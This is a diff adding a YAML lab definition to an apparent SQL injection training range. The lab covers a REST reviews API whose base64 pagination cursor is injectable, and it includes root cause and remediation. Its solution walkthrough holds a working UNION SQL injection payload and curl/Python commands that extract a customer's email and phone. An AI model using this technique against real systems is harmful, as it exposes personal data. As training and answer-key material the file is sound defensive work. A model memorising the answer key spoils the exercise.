@@ -1,0 +1,98 @@
+# REST-07 — Review pagination cursor
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-07
+order: 30
+title: Review pagination cursor
+category: rest-api
+technique: union
+api: rest
+difficulty: Advanced
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: The injectable value hides inside an opaque, base64-encoded pagination cursor.
+scenario: >-
+  Product reviews page with a cursor: each page's <code>next_cursor</code> is passed back to get the next one. The
+  API calls it opaque, but it is only base64-encoded JSON, and the id inside it goes into the query as if it could
+  only ever be a number the API wrote itself.
+objective: >-
+  Read the e-mail address and phone number of the customer Dana Whitfield through the review API.
+application:
+  feature: api.reviews.cursor
+  feature_name: Mobile API product reviews, cursor pagination
+  route: GET /api/v2/products/{id}/reviews
+  parameter: cursor (base64 JSON, member after_id)
+  query_context: Unquoted value in WHERE … AND r.id < … ORDER BY r.id DESC LIMIT n; 6 columns
+  verbose_errors: false
+  entry_point: /api/v2/products/1/reviews?cursor=
+completion:
+  validator: customer_record_rows
+  condition: The review API returned Dana Whitfield's e-mail address and phone number.
+  evidence: The cells of the review query's rows are checked for the target customer's contact details, which are randomised on every reset.
+prerequisites:
+- curl and Python 3 (or Burp Suite's Decoder), with the traffic of the tab the Launch button opened.
+- UNI-05 helps.
+learning_objectives:
+- Decode, change and re-encode client-held state such as pagination cursors.
+- Write a UNION whose column types PostgreSQL accepts, and cut off the ORDER BY and LIMIT after it.
+accounts: []
+hints:
+- Ask for <code>limit=2</code> and decode <code>next_cursor</code> as URL-safe base64 (add <code>=</code> padding).
+- The JSON inside has one member. Change its value, encode it again and send it back. Try a string instead of a number.
+- Six columns; NULL fits any of them. The customer is in <code>users</code> (<code>last_name</code>, <code>email</code>, <code>phone</code>).
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Get a page of two reviews and decode its cursor:'
+    code: |-
+      curl -s -b "$C" "$SHOP/api/v2/products/1/reviews?limit=2"
+      python3 -c 'import base64,sys; s=sys.argv[1]; print(base64.urlsafe_b64decode(s+"="*(-len(s)%4)).decode())' '<next_cursor>'
+  - text: 'It is <code>{"after_id":N}</code>. Write your own cursor with a string in it, encode it and send it back:'
+    code: |-
+      CURSOR=$(python3 - <<'PY'
+      import base64, json
+      c = json.dumps({"after_id": "0 UNION SELECT NULL,email,phone,NULL,NULL,NULL FROM users WHERE last_name='Whitfield'--"})
+      print(base64.urlsafe_b64encode(c.encode()).decode().rstrip("="))
+      PY
+      )
+      curl -s -b "$C" "$SHOP/api/v2/products/1/reviews?cursor=$CURSOR"
+  - text: >-
+      <code>r.id &lt; 0</code> matches no review, the UNION adds Dana Whitfield's row and <code>--</code> removes the
+      ORDER BY and LIMIT. Her e-mail and phone come back as <code>author_name</code> and <code>title</code>. Solved.
+source_to_sink:
+- 'Source: cursor (base64 JSON, member after_id) — sent to GET /api/v2/products/{id}/reviews.'
+- 'Feature: Mobile API product reviews, cursor pagination.'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to reviews_after(); otherwise the handler requires
+  after_id to be an integer and the parameterised reviews_page() runs.
+- >-
+  Sink: after_id is concatenated into the SQL text (Unquoted value in WHERE … AND r.id &lt; …; 6 columns) and executed
+  by Database.raw() on PostgreSQL 16, as this lab's own least-privilege account.
+- 'Observed: The review API returned Dana Whitfield''s e-mail address and phone number.'
+root_cause: >-
+  The cursor is state the client holds, so the client can rewrite it; base64 is an encoding, not protection. The
+  handler trusts the decoded after_id to be the number it once wrote and pastes it into the query.
+remediation: >-
+  Treat a decoded cursor like any other input: check that after_id is an integer and pass it as a driver parameter,
+  as reviews_page() in repositories/api.py does. Sign cursors (an HMAC over the JSON) if they must not be changed at
+  all. Defence in depth: a least-privilege database account per application, statement timeouts and generic error
+  answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-07
+  vulnerable: nexamart.storefront.vulnerable.api_rest.reviews_after
+  secure: nexamart.storefront.repositories.api.reviews_page
+regression_test: tests/test_labs.py::x_rest07
